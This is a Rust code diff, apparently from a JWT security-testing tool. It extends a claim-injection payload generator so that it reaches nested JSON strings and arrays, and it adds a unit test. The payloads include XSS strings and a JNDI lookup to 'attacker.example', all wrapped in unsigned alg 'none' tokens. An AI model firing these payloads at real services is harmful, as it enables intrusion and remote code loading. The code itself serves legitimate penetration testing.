@@ -1790,6 +1790,23 @@ pub fn generate_kid_injection_payload(token: &str) -> Result<Vec<String>> {
 pub fn generate_claim_injection_payload(token: &str) -> Result<Vec<String>> {
     let base = extract_claims_map(token)?;
 
+    fn replace_strings(value: &mut serde_json::Value, injection: &str) {
+        match value {
+            serde_json::Value::String(_) => *value = json!(injection),
+            serde_json::Value::Array(values) => {
+                for value in values {
+                    replace_strings(value, injection);
+                }
+            }
+            serde_json::Value::Object(values) => {
+                for value in values.values_mut() {
+                    replace_strings(value, injection);
+                }
+            }
+            _ => {}
+        }
+    }
+
     let injections = [
         "<script>alert(1)</script>",
         "\"><img src=x onerror=alert(1)>",
@@ -1808,9 +1825,7 @@ pub fn generate_claim_injection_payload(token: &str) -> Result<Vec<String>> {
     for inj in injections {
         let mut c = base.clone();
         for v in c.values_mut() {
-            if v.is_string() {
-                *v = json!(inj);
-            }
+            replace_strings(v, inj);
         }
         c.insert("name".into(), json!(inj));
         payloads.push(none_token_from_claims(&c)?);
@@ -3117,6 +3132,27 @@ mod tests {
             let h = get_header_from_token(p).expect("header");
             assert_eq!(h.get("alg").unwrap().as_str().unwrap(), "none");
         }
+    }
+
+    #[test]
+    fn test_claim_injection_reaches_nested_strings_and_arrays() {
+        let claims = json!({
+            "profile": { "display_name": "Alice" },
+            "labels": ["reader", { "team": "blue" }],
+        });
+        let claims_b64 = URL_SAFE_NO_PAD.encode(serde_json::to_vec(&claims).unwrap());
+        let token = format!("e30.{claims_b64}.signature");
+        let payloads = generate_claim_injection_payload(&token).expect("nested claim probes");
+        let jndi = "${jndi:ldap://attacker.example/x}";
+
+        let nested = payloads
+            .iter()
+            .map(|payload| decode_claims(payload))
+            .find(|claims| claims["name"] == jndi)
+            .expect("JNDI variant");
+        assert_eq!(nested["profile"]["display_name"], jndi);
+        assert_eq!(nested["labels"][0], jndi);
+        assert_eq!(nested["labels"][1]["team"], jndi);
     }
 
     #[test]
